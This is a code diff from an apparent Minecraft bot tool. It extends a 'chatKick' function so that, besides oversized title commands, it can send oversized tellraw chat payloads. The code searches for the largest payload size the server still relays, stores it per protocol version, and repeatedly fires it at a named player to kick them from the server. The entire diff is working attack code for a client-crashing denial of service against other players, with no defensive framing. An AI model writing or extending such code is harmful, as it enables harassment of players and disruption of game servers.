@@ -307,19 +307,19 @@ function chatTitle(target, refs) {
 
 // The key a remembered size is stored under: a different protocol version is a
 // different packet ceiling, so it starts over rather than reusing the old one.
-function chatRefKey(bot) {
+function chatRefKey(bot, tellraw = false) {
     const version = bot?.client?.version || bot?.version || 'unknown';
-    return `${CHAT_REF_KEY}:${version}`;
+    return `${tellraw ? 'chat_tellraw' : 'chat_title'}:${version}`;
 }
 
 // The ref count this server delivered last time, or 0 when there is none yet.
 // `kick` shows it in its greeting; `chatKick` uses it to skip the search.
-function rememberedChatRefs(ctx) {
+function rememberedChatRefs(ctx, tellraw = false) {
     const bot = ctx?.bot;
     const store = ctx?.store;
     if (!bot?.id || typeof store?.getPayloadSize !== 'function') return 0;
     try {
-        const refs = Math.floor(Number(store.getPayloadSize(bot.id, chatRefKey(bot))));
+        const refs = Math.floor(Number(store.getPayloadSize(bot.id, chatRefKey(bot, tellraw))));
         return Number.isFinite(refs) && refs >= CHAT_MIN_REFS ? refs : 0;
     } catch {
         return 0;
@@ -332,26 +332,31 @@ function rememberedChatRefs(ctx) {
 // walk down from the top. A known size is checked first: it is one probe when it
 // still works, and the search when it does not. Returns 0 when nothing arrived
 // even at the floor.
-async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS, knownRefs = 0 } = {}) {
+async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS, knownRefs = 0, tellraw = false } = {}) {
     const client = ctx.bot?.client;
     const name = ctx.bot?.server?.username;
     if (!client || !name) return 0;
 
+    const events = tellraw
+        ? ['chat', 'system_chat', 'player_chat', 'profileless_chat', 'disguised_chat']
+        : ['set_title_text'];
+    const commandFor = refs => (tellraw ? chatTellraw(name, refs) : chatTitle(name, refs));
+
     const arrives = refs => new Promise(resolve => {
         let settled = false;
+        const onPacket = packet => {
+            if (JSON.stringify(packet).length >= CHAT_PROBE_FLOOR) finish(true);
+        };
         const finish = value => {
             if (settled) return;
             settled = true;
             clearTimeout(timer);
-            client.removeListener('set_title_text', onTitle);
+            for (const event of events) client.removeListener(event, onPacket);
             resolve(value);
         };
-        const onTitle = packet => {
-            if (JSON.stringify(packet).length >= CHAT_PROBE_FLOOR) finish(true);
-        };
         const timer = setTimeout(() => finish(false), probeMs);
-        client.on('set_title_text', onTitle);
-        if (!ctx.run(chatTitle(name, refs))) finish(false);
+        for (const event of events) client.on(event, onPacket);
+        if (!ctx.run(commandFor(refs))) finish(false);
     });
 
     let lo = CHAT_MIN_REFS;
@@ -384,7 +389,7 @@ async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_
 async function chatKick(
     ctx,
     target,
-    { startRefs = CHAT_START_REFS, probeMs, shots = CHAT_SHOTS, knownRefs = null } = {}
+    { startRefs = CHAT_START_REFS, probeMs, shots = CHAT_SHOTS, knownRefs = null, tellraw = false } = {}
 ) {
     const name = String(target || '').trim();
     if (!name) return { ok: false, error: 'No player named.' };
@@ -407,9 +412,9 @@ async function chatKick(
     ctx.bot.payloadQuiet = true;
     try {
         const remembered = knownRefs === null
-            ? rememberedChatRefs(ctx)
+            ? rememberedChatRefs(ctx, tellraw)
             : Math.max(0, Math.floor(Number(knownRefs) || 0));
-        const refs = await probeChatRefs(ctx, { startRefs, probeMs: wait, knownRefs: remembered });
+        const refs = await probeChatRefs(ctx, { startRefs, probeMs: wait, knownRefs: remembered, tellraw });
         if (!refs) {
             return { ok: false, error: 'No size reached the bot; the server drops the payload at every size tried.' };
         }
@@ -418,14 +423,15 @@ async function chatKick(
         // instead of searching for it again.
         if (ctx.bot?.id && typeof ctx.store?.setPayloadSize === 'function') {
             try {
-                ctx.store.setPayloadSize(ctx.bot.id, chatRefKey(ctx.bot), refs);
+                ctx.store.setPayloadSize(ctx.bot.id, chatRefKey(ctx.bot, tellraw), refs);
             } catch {
                 // memory is an optimisation; a failed write must not lose the kick
             }
         }
 
+        const shotCommand = tellraw ? chatTellraw(name, refs) : chatTitle(name, refs);
         for (let shot = 0; shot < shots; shot += 1) {
-            if (!ctx.run(chatTitle(name, refs))) {
+            if (!ctx.run(shotCommand)) {
                 return { ok: false, error: `The core stopped after ${shot} shot(s).`, refs };
             }
             if (shot + 1 < shots) await sleep(CHAT_SHOT_GAP_MS);
